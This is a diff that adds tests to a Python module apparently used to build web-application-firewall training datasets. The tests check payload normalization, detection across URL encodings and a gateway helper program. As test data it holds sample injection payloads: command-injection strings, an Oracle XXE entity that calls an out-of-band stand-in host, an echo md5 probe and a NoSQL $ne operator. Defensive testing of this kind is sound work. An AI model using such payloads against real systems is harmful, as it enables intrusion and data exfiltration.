@@ -5,6 +5,7 @@ from __future__ import annotations
 import collections
 import json
 import random
+import sys
 import re
 import urllib.parse
 from pathlib import Path
@@ -33,7 +34,9 @@ from wafi_datasets.core.taxonomy import (
 )
 from wafi_datasets.generators.wafi_rare_families import WafiRareFamiliesGenerator
 from wafi_datasets.pipeline.format_twins import format_twins, hide_attack, php_serialize
+from wafi_datasets.pipeline.gateway_fields import GatewayFields
 from wafi_datasets.pipeline.ml_export import (
+    KeptOut,
     _carries_known_payload,
     _sample_benign_by_source,
     annotate_train_similarity,
@@ -161,6 +164,14 @@ def test_attack_shape_ignores_random_markers_and_the_text_before_the_payload() -
     first = attack_shape("fb.1.1750668951|echo q4svs0t21g po8bikyq7o||a #'")
     assert first == attack_shape("SID=abcdef%7Cecho%20icbm9xqh21%20c6qp7vfps0%7C%7Ca%20%23'")
     assert first != attack_shape("fb.1.1750668951|nslookup q4svs0t21g.example||a #'")
+    entity = "x'||xmltype('<!DOCTYPE root [ <!ENTITY %% %s SYSTEM \"http://oob.example/\">')"
+    assert attack_shape(entity % "fhklu") == attack_shape(entity % "grorj")
+
+
+def test_an_exam_question_is_recognised_in_any_encoding() -> None:
+    exam = KeptOut(["%3Cb%3Ehi%3C/b%3E"])
+    assert "<b>hi</b>" in exam and "%253Cb%253Ehi%3C%2Fb%3E" in exam
+    assert "<b>hello</b>" not in exam
 
 
 def test_noisy_family_labels_keep_the_attack_and_take_the_family_from_the_content() -> None:
@@ -381,6 +392,13 @@ def test_quality_checks_notice_what_once_went_wrong(tmp_path: Path) -> None:
     assert "DOCTYPE" not in text
 
 
+def test_a_stated_payload_is_found_whether_or_not_it_was_decoded() -> None:
+    wire = "%27%3Becho%20md5(1)%3B%27"
+    assert _carries_known_payload("';echo md5(1);'", wire) and _carries_known_payload(wire, "';echo md5(1);'")
+    assert not _carries_known_payload("1", wire)
+    assert value_has_strong_attack_construct("json.user.$ne", surface="body_arg")
+
+
 def test_the_verified_exam_is_final(tmp_path: Path) -> None:
     from types import SimpleNamespace
 
@@ -395,6 +413,28 @@ def test_the_verified_exam_is_final(tmp_path: Path) -> None:
         out.write({"value": "changed"})
     with pytest.raises(ValueError, match="is final"):
         load_verified_exam(SimpleNamespace(repo_root=tmp_path), {**spec, "path": "exam.jsonl.zst"}, include_param_key=False, to_mask=lambda _langs: 1)
+
+
+def test_values_come_from_the_gateways_program_in_step_with_the_requests(tmp_path: Path) -> None:
+    program = tmp_path / "fields"
+    program.write_text(
+        f"#!{sys.executable}\n"
+        "import json, sys\n"
+        "for line in sys.stdin:\n"
+        "    r = json.loads(line)\n"
+        "    if r['uri'] == '/stop': sys.exit(3)\n"
+        "    bad = r['uri'] == '/bad'\n"
+        "    print(json.dumps(None if bad else [['header', 'X-Name', r['uri']], ['query', 'Key', r['body']]]), flush=True)\n"
+    )
+    program.chmod(0o755)
+    with GatewayFields(program) as fields:
+        assert fields({"uri": "/\u00e9\n", "body": "a\nb"}) == [("header", "x-name", "/\u00e9\n"), ("query", "Key", "a\nb")]
+        with pytest.raises(ValueError, match="r7"):
+            fields({"uri": "/bad", "id": "r7"})
+        assert fields({"uri": "/2"})[0][2] == "/2"
+        with pytest.raises(RuntimeError, match="exit 3"):
+            for _ in range(2):
+                fields({"uri": "/stop"})
 
 
 def test_php_serialize_writes_what_php_writes() -> None:
